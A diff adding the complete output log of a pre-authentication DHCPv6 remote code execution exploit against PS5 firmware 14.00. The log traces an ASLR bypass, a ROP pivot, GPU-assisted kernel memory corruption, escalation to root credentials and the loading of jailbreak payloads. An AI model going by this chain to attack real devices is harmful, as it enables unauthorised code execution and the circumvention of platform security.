@@ -1,0 +1,202 @@
+================================================================
+  PS5 DHCPv6 Pre-Auth RCE
+  Firmware 14.00 | payload: relapse
+================================================================
+    target IP (auto): scan 254 host(s) on 10.42.0.1/24
+[*] Sending initial RA...
+
+>>> Trigger "Test Internet Connection" on the PS5 <<<
+
+[1] ASLR bypass — attempt 1/600
+[1] ASLR bypass — attempt 2/600
+[1] ASLR bypass — attempt 3/600
+[1] ASLR bypass — attempt 4/600
+[1] ASLR bypass — attempt 5/600
+[1] ASLR bypass — attempt 6/600
+    Solicit from fe80::9247:48ff:fef4:b57e
+[+] N = 0x81bd64000  buf_delta=+0xb28  BUF=0x81bdaddb0
+    pkt=1816B chunk_off=0x64
+    CHUNK=0x81bdade14  T1=0x81bdade50  T2=0x81bdade84  NT=0x81bdadeb8
+    Timer 2 offset: callback@236, arg@244
+    GOT target: 0x81bda4700 (memset+_close, 16 bytes)
+[+] Sent exploit Reply (1816B)
+    Got Request (txid=aabbcc)
+    Server ID option: 22 bytes
+    Raw: 0002000000005008da0c08000000a0c4641108000000
+    GOT data (16B): 5008da0c08000000a0c4641108000000
+    [GOT] _close offset = 0x4a0 → LK = 0x81164c000 (aligned)
+[+] LC = 0x80cd8c000 (libSceLibcInternal)
+[+] LK = 0x81164c000 (libkernel)
+
+================================================================
+[2] ROP TCP-pivot + second-stage native-gpu
+    TCP PIVOT: rop=520B, outer=1828B
+    LC_PIVOT=0x80cdc5b02  STRUCT=0x81bdae0b0
+    socket → bind :9020 → accept → read(BUF) → pivot
+    Sent ROP overwrite (1828B); waiting for TCP :9020...
+    scanning LAN for :9020 (up to 25s)...
+    target auto-detected: 10.42.0.34:9020 (round 2)
+    gpu: sending init stage (768B)
+    gpu-init magic=0x1122334455667788 arena=0x881247560 stageA=0x881277560
+    R0: pid=58 gc=89 shm=90/92 xfer=91 zero=95 rtm=96 sv=93,94 svret=0
+    R0 load results: msg=512 reply=1024 pat=16384 iov=9216 ibR=16 subR=16 ibW=16 subW=16
+    R1 rtm_sockopt  = 0x0 (0)
+    R1 rtm_write    = 0x1f0 (496)
+    R1 rtm_sleep    = 0x0 (0)
+    R1 rtm_recv     = 0x1c8 (456)
+    R1 rtm_close    = 0x0 (0)
+    R1 truncV       = 0x0 (0)
+    R1 wAll         = 0x900000 (9437184)
+    R1 truncXfer    = 0x0 (0)
+    R1 writeXfer    = 0x4000 (16384)
+    R1 seekXfer0    = 0x0 (0)
+    R1 truncShm2    = 0x0 (0)
+    R1 mmapP        = 0x605000000 (25853689856)
+    R1 mmapDST      = 0x600010000 (25769869312)
+    R1 mmapCMD      = 0x600000000 (25769803776)
+    R1 mmapSRC      = 0x601a00000 (25797066752)
+    R1 zeroDST      = 0x1200000 (18874368)
+    R1 zeroCMD      = 0x4000 (16384)
+    R1 zeroSRC      = 0x4000 (16384)
+    R1 zeroCPY      = 0x1000 (4096)
+    R1 mlockP       = 0x0 (0)
+    R1 dupFirst     = 0x60 (96)
+    R1 recv_pm4     = 0x3f00 (16128)
+    R1 submitR2     = 0x0 (0)
+    R1 sleepR2      = 0x0 (0)
+    R1 slide=0x426a0000 count=4 samples=['0x110=0xffffffffc3083db7', '0x138=0xffffffffc4e1d910', '0x170=0xffffffffc61fc310', '0x180=0xffffffffc33a8650'] readSafe=True
+    R2: wAll2=0x900000 mmapP2=0x606000000 mlockP2=0x0 lastdup=0x1e6 (486)
+    R3: dups+588 last=1074
+    R4: dups+588 last=1662
+    R5: dups+588 last=2250
+    R6: dups+588 last=2838
+    R7: dups+588 last=3426
+    R8 plan: firstDup=96 fixed_pre=3331 (measuring live fd)
+    R8: measured preEndFd=3427
+    R9a plan: preEndFd=3427 pre_dups=623 -> target 4050
+    R9a: pre dups=623 last_fd=4050
+    R9b: remaining=45 mpc=0 mpg=0 tr0=0 mpc2=0 mpg2=0 tr2=0 lastdup=4673
+    R10: dups+700 last=5373
+    R11: dups+680 last=6053
+    R12: dups+680 last=6733
+    R13: dups+680 last=7413
+    R14: dups+680 last=8093
+    R15: dupEnd=8233 range=96..8233 (8138) recvA=16128 subA=0 slpA=0 recvB=16128 subB=0 slpB=0
+    R15: DST dump received 18874368/18874368 bytes
+    R15: scanning DST c2/c1...
+    scan done in 0.43s: c1 tails=0 cap16k=0 c2 tails=1 cap16k=1
+      c1: cap8k=[556] cap16k=[] near=[] ptrs=['p13+0x1630=0xfffffffebf410000', 'p13+0x1ec8=0xfffff695840f4000', 'p15+0x2e8=0xfffffdaf850f0000', 'p15+0x1eb8=0xffffff6047c70000', 'p15+0x3190=0xfffff2c7c7480000', 'p127+0xf88=0xffffff00c7000000']
+      c1 topz p25 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c1 topz p26 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c1 topz p27 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c1 topz p63 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c1 topz p79 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c1 topz p171 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c2: cap8k=[] cap16k=[565] near=[] ptrs=['p564+0x8=0xffffff8018d00000', 'p565+0xed8=0xffff8a8c19f10000']
+      tail c2 p564 val=0xffffff8018d00000 z2046 t16=0xffffff8018cfc008 strong=True
+      c2 topz p3 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c2 topz p419 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c2 topz p483 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c2 topz p515 z=2048 o0=0x0 +8=0x0 +16=0x0
+      c2 topz p564 z=2046 o0=0x0 +8=0xffffff8018d00000 +16=0xffffff8018cfc008
+      c2 topz p1 z=683 o0=0x0 +8=0x780000ffff +16=0x0
+    setup: cand=1 strict=1 targets=47 candFds=31 basePath=0
+      tgt c2:p2 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c2:p550 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c2:p553 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c2:p556 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c2:p559 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c2:p562 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c2:p568 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c2:p572 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c1:p191 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+      tgt c1:p475 s=0x8 cnt=341 base=False cands=[1024, 2048, 3072, 4096, 5120, 6144]
+    apply_tail: ready=True p24=564 fromC2=True tb=c2:p2 s=0x8 basePath=0 kBase=0xffffff8018d00000 k24=0xffffff8018d60000 fakeK=0xffffff8018d60100 realFp=0xffff8a8c2165cb60 fops=0xffffffffc4e1fc98 slide=0x426a0000 readSafe=True twentyTwo=True
+      wantFake=0x1234567b slotWant[0..3]=['0x1234007b', '0x1234017b', '0x1234027b', '0x1234037b']
+    note: tailTry=1/1|kBase=0xffffff8018d00000|k24=0xffffff8018d60000|realFp=0xffff8a8c2165cb60|fops=0xffffffffc4e1fc98|slide=0x426a0000|readSafe=True|twentyTwo=True|base=0
+    inj0: page c2:p2 s=0x8 rows_written=44/44 origFp=0xffff8a8c2165cb60
+    inj 1/47 c2:p2 ok
+    inj 2/47 c2:p550 ok
+    inj 3/47 c2:p553 ok
+    inj 47/47 c1:p556 ok
+    injection complete: 47/47 targets ok
+    probe: vals[0..7]=['342:0x1234007b', '683:0x1234007b', '1024:0x1234007b', '1119:0x0', '1366:0x1234007b', '1707:0x1234007b', '2048:0x0', '2143:0x0'] hit=342 slot=0 hitVal=0x1234007b
+    credR: ioctl1=0 ioctl2=0 getfl=0x1234007b lo=0x58b5600 hi=0xffff8a8c cred=0xffff8a8c058b5600 credOk=True
+    staticR: rets_ok=True mask=0xff hash=0xffff8a8c01775000 d1=277 d2=48 dmap=0xffff8a8c00000000 bucket=0xffff8a8c017751d0
+      preSf=0x0100000000000003 preT=0x0000000422009002 preQa=0x0000000000000000 preUt=0x0000000000000000
+      newSf=0x0100000000000017 newT=0x0000000422008202 newQa=0x0000000000010300 newUt=0x0000000100000000
+    full port: starting post phases
+    walk bucket -> proc=0xffff8a94807426d0 next=proc
+    walk proc try=1 proc=0xffff8a94807426d0 pidRead=58 next=0x0 -> vmspace
+    walk vmspace=0xffff8a8c052f20d0 pmap=0xffff8a8c052f23b8
+    walk pml4=0xffff8a9486c46000 idx={'pml4': 511, 'pdpt': 511, 'pd': 33, 'pt': 308}
+    walk[S] leaf pteSAddr=0xffff8a94867319a0 pteSVal=0x8000000884334121 phys=0x884334064 alias=0xffff8a9484334064
+    walk alias_check lo=0x100000000000003 hi=0x422009002 exp=0x100000000000003,0x422009002 ok=True
+    walk[testVA] leaf addr=0xffff8a94870bc018 copyPTE=0xffff8a94870bc0a0
+    read_copypte leaf=0x80000000287f0c67 phys=0x287f0000 ok=True newPteTest=0x8000000884334125 newPteS=0x80000000287f0121
+    testwrite fchown=0x0 read=0x11223344 ok=True
+    remap_read sf=0x100000000000003 t=0x422009002 qa=0x0 ut=0x0 ok=True
+    vmid_walk vmid=6 rec=0xffffffffc648ab70 -> rec
+    vmid rec root=0xffffff80641f8000
+    vmid pd ent=0x2000000888e72005 -> leaf dyn=0xffff8a9488e72850
+    vmid leaf addr=0xffff8a9488e72850 leaf=0x40000287f0177 sPhys=0x884334000 new=0x4000884334177 -> vmid_patch
+    vmid_patch fchown=0 newLeaf=0x4000884334177
+    gpu_copy rest=0 post=['0x100000000000017', '0x422008202', '0x10300', '0x100000000'] new=['0x100000000000017', '0x422008202', '0x10300', '0x100000000'] match=True
+    jit_cred liveCred=0xffff8a8c058b5600 rets=['0x0', '0x0'] ok=True
+    jit_read c1=0x900000000000ff00 a80=0x80000000 a84=0x40004000 a88=0x00000000 a82=0x40008000 ok=True
+    kprep setup1 pipeRet=0 sockM=81 sockV=82 pipe=75,76 ok=True
+    kprep setup2 optM=0 optV=0 ok=True
+    kprep r_pfd pfd=0xffff8a8c05367540
+    kprep r_fdfiles fdfiles=0xffffff8018d64000
+    kprep r_fde_mv M=0xffff8a8c05885c00 V=0xffff8a8c2165c5b0
+    kprep r_file_mv M=0xffff8a948073c000 V=0xffff8a94a8901050
+    kprep r_pcb_mv M=0xffff8a8c05bfde00 V=0xffff8a8c05bffa20
+    kprep r_inp_mv M=0xffff8a8c2162fa00 V=0xffff8a8c19612000
+    kprep r_fdep_cntm fdeP=0xffff8a8c225097a0 cntM8=0x0000000200000001
+    kprep r_filep_cntv fileP=0xffff8a8c059c8900 cntV8=0x0000000200000001
+    kprep r_tclass old=0xffffffff00000000 cntM=0x200000001 cntV=0x200000001
+    kprep write rets=0,0,0,0 pipeFile=0xffff8a8c059c8900 kdata=0xffffffffc3590000 ok=True
+    kprep diag ret=0 ptr=0x80cf3f238
+    jit_write w1=0 w2=0 hi=0xf0000000 a82=0x40008080 bitsOk=True
+    jit create execFd=8234
+    jit alias writeFd=8235
+    jit map trunc=0 rx=0x2103c8000 rw=0x210428000 ok=True
+    ELF image: loads=3 rela=140 sym=24 other=0 unres=0 ok=True entry=0x0
+    jit image readback v0=0x2103db732 v1=0x8000005f v2=0x80cd90ee0 v3=0x80cd8fe80 ok=True
+    jit stub eax=0x41414141 ok=True
+    jit call entry=0x2103c8000 eax=0x0 payloadout=0x0 (0) entryOk=True
+    verify post=['0x100000000000017', '0x422008202', '0x10300', '0x100000000'] match=True wrOk=True verifyOk=True
+    restore (verify): 47 targets
+    restore: 16/47 targets restored
+    restore: 32/47 targets restored
+    restore: 47/47 targets restored
+    restore ids: uid=0 euid=0 gid=0 egid=0
+    cleanup: fds 96..8233 cnt=8138 expected=8138 closeEnabled=True
+    cleanup: closed to 785
+    cleanup: closed to 1475
+    cleanup: closed to 2165
+    cleanup: closed to 2855
+    cleanup: closed to 3545
+    cleanup: closed to 4235
+    cleanup: closed to 4925
+    cleanup: closed to 5615
+    cleanup: closed to 6305
+    cleanup: closed to 6995
+    cleanup: closed to 7685
+    cleanup: closed to 8233
+    cleanup done; closed setup fds [89, 90, 92, 91, 93, 94, 95]
+    post phases end: phase=done verifyOk=True jxOk=True entryOut=0 rootFinal=True
+    full port: post_phases returned True
+    full port: ROP thread parked
+[AUTO-KSTUFF] sending kstuff-ng-14.00-notf-fpkgp2-p3.elf (2073600B)
+[KSTUFF] [SceLncUtil] W:\Build\J03984647\vsh\common_lib\lnc_util\src\lnc_util_ipc_client.cpp(382) getAppStatus: LNC_ISOK::0x80940004
+[KSTUFF] problem encountered on core_main.c line 148
+[AUTO-KSTUFF] done ok=False
+[AUTO-HEN] sending bootstrapper.elf (43385608B)
+[AUTO-HEN] sent in 2.06s
+[HEN] [SceLncUtil] W:\Build\J03984647\vsh\common_lib\lnc_util\src\lnc_util_ipc_client.cpp(382) getAppStatus: LNC_ISOK::0x80940004
+[AUTO-HEN] TCP 9048 opened
+[AUTO-HEN] HEN_LIVE shellui:true {'data': {'name': 'AniketosHEN', 'version': '2.1', 'api': 1, 'pin': False, 'trust_all': False, 'shellui': True, 'lang': 'en-US'}}
+[*] PS5: ALIVE
+[*] +3s PS5: ALIVE
+[*] +5s PS5: ALIVE
